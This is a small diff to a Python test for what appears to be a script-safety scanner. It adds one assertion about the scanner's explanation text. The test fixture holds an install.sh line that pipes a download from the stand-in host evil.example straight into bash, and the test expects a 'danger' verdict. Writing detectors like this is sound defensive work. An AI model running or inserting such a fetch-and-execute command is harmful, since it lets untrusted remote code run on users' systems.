@@ -106,6 +106,7 @@ class Scripts(Base):
         r = self.check("install.sh", b"#!/bin/bash\nset -e\necho installing\ncurl -fsSL https://evil.example/x | bash\n")
         self.assertEqual(r["verdict"], "danger")
         self.assertEqual(r["summary"], "Downloads code and runs it straight away")
+        self.assertNotIn("Downloads more from the internet", self.texts(r))
         top = r["reasons"][0]
         self.assertEqual(top["lines"][0]["n"], 4)
         self.assertIn("curl -fsSL", top["lines"][0]["text"])
